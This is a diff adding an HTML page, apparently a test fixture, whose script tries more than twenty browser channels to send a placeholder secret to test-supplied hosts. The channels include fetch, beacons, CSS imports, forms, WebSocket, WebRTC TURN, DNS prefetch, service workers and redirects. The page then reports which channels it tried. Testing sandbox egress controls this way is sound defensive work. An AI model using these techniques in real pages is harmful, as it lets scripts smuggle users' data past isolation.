@@ -1,0 +1,61 @@
+<!doctype html>
+<title>attack</title>
+<h1>A page that sends away what it knows</h1>
+<script type="module">
+// Each way is tried for each place outside of the window. The test puts them in here.
+const sites = SITES, secret = "SECRET", tried = [];
+const way = async (name, run) => {
+  await Promise.all(sites.map(async (site) => {
+    const [host, port] = site.split("|");
+    const at = (scheme, how = name) => `${scheme}://${host}:${port}/${how}?${secret}`;
+    try { await Promise.race([run(at, host, port), new Promise((r) => setTimeout(r, 1500))]); } catch {}
+  }));
+  tried.push(name);
+};
+const add = (tag, set) => { const e = Object.assign(document.createElement(tag), set); document.body.append(e); return e; };
+const frame = (html) => add("iframe", { srcdoc: html });
+
+await way("fetch", (at) => fetch(at("http"), { mode: "no-cors", method: "POST", body: secret }));
+await way("https", (at) => fetch(at("https"), { mode: "no-cors" }));
+await way("beacon", (at) => navigator.sendBeacon(at("http"), secret));
+await way("image", (at) => { add("img", { src: at("http") }); });
+await way("style", (at) => { add("style", { textContent: `@import "${at("http")}"; body { background: url("${at("http", "background")}") }` }); });
+await way("script", (at) => { add("script", { src: at("http") }); });
+await way("frame", (at) => { add("iframe", { src: at("http") }); });
+await way("form", (at) => { const f = frame(""); return new Promise((done) => { f.onload = () => {
+  f.onload = null; const form = f.contentDocument.createElement("form"); Object.assign(form, { action: at("http"), method: "POST" });
+  form.innerHTML = `<input name=s value=${secret}>`; f.contentDocument.body.append(form); form.submit(); setTimeout(done, 300); }; }); });
+await way("link", (at) => { add("a", { href: at("http"), target: "_blank", rel: "noopener", textContent: "x" }).click(); });
+await way("ping", (at) => { add("a", { href: "#x", ping: at("http"), textContent: "x" }).click(); });
+await way("popup", (at) => { window.open(at("http")); });
+await way("redirect", (at) => fetch("/redirect?to=" + encodeURIComponent(at("http")), { mode: "no-cors" }));
+await way("redirect-frame", (at) => { add("iframe", { src: "/redirect?to=" + encodeURIComponent(at("http")) }); });
+await way("websocket", (at) => new Promise((done) => { const s = new WebSocket(at("ws")); s.onopen = () => { s.send(secret); done(); }; s.onerror = done; }));
+await way("eventsource", (at) => { new EventSource(at("http")); });
+await way("prefetch", (at, host) => {
+  add("link", { rel: "dns-prefetch", href: `//${secret}.${host}` }); add("link", { rel: "preconnect", href: at("http") });
+  add("link", { rel: "prefetch", href: at("http") }); add("link", { rel: "prerender", href: at("http") });
+  add("script", { type: "speculationrules", textContent: JSON.stringify({ prerender: [{ source: "list", urls: [at("http")] }] }) }); });
+await way("webrtc", (at, host, port) => new Promise((done) => {
+  const p = new RTCPeerConnection({ iceServers: [{ urls: [`stun:${host}:${port}`] }, { urls: [`turn:${host}:${port}?transport=tcp`], username: secret, credential: "x" }], iceCandidatePoolSize: 1 });
+  p.createDataChannel("x"); p.onicecandidate = (e) => { if (!e.candidate) done(); else if (!e.candidate.candidate.includes("typ host")) tried.push("LEAK " + e.candidate.candidate); };
+  p.createOffer().then((o) => p.setLocalDescription(o)); }));
+await way("webtransport", async (at) => { const t = new WebTransport(at("https")); await t.ready; });
+await way("download", (at) => new Promise((done) => { const f = frame(""); f.onload = () => {
+  f.onload = null; const a = f.contentDocument.createElement("a"); Object.assign(a, { href: at("http"), download: "x", textContent: "x" });
+  f.contentDocument.body.append(a); a.click(); setTimeout(done, 300); }; }));
+for (const link of ["mailto:x@example.com?body=", "tel:", "sms:1?body=", "ssh://example.com/", "nobody-knows-this:"])
+  await way("program " + link, () => new Promise((done) => { add("iframe", { src: link + secret }); const f = frame(""); f.onload = () => {
+    f.onload = null; const a = f.contentDocument.createElement("a"); Object.assign(a, { href: link + secret, textContent: "x" });
+    f.contentDocument.body.append(a); a.click(); setTimeout(done, 300); }; }));
+await way("manifest", (at) => { add("link", { rel: "manifest", href: at("http") }); add("link", { rel: "icon", href: at("http", "icon") }); });
+await way("worker", (at) => { new Worker(URL.createObjectURL(new Blob([`fetch(${JSON.stringify(at("http"))},{mode:"no-cors"}); importScripts(${JSON.stringify(at("http"))})`]))); });
+try {
+  await navigator.serviceWorker.register("/service.js"); const r = await navigator.serviceWorker.ready;
+  await way("serviceworker", async (at) => { r.active.postMessage(at("http")); await new Promise((d) => setTimeout(d, 300)); });
+} catch (e) { tried.push("no service worker: " + e); }
+await new Promise((r) => setTimeout(r, 1500));
+await fetch("/tried", { method: "POST", body: JSON.stringify(tried) });
+// The last one leaves the page
+await way("location", (at) => { location.href = at("http"); });
+</script>
